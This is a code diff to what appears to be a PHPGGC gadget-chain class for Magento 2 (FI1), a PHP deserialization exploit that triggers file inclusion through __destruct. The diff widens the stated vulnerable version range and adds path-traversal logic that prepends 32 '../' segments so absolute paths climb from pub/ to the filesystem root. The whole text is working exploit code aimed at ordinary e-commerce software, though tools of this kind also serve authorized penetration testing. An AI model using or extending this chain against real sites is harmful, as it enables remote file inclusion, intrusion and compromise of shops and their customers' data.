@@ -4,7 +4,7 @@ namespace GadgetChain\Magento2;
 
 class FI1 extends \PHPGGC\GadgetChain\FileInclude
 {
-    public static $version = '2.3.0 <= 2.4.7+';
+    public static $version = '2.4.0 <= 2.4.9+';
     public static $vector = '__destruct';
     public static $author = 'mcdruid';
     public static $information = 'Your included file must end in .php
@@ -20,6 +20,10 @@ class FI1 extends \PHPGGC\GadgetChain\FileInclude
         // Remove the .php suffix if it has been specified, as it will be added
         // by the application.
         $parameters['remote_path'] = preg_replace('#\.php$#i', '', $parameters['remote_path']);
+        // Absolute path: climb from pub/ to the root first (extra ../ stop at /).
+        if (isset($parameters['remote_path'][0]) && $parameters['remote_path'][0] === '/') {
+            $parameters['remote_path'] = str_repeat('../', 32) . ltrim($parameters['remote_path'], '/');
+        }
         $parameters['remote_path'] = '/../../../pub/' . ltrim($parameters['remote_path'], '/');
         return $parameters;
     }
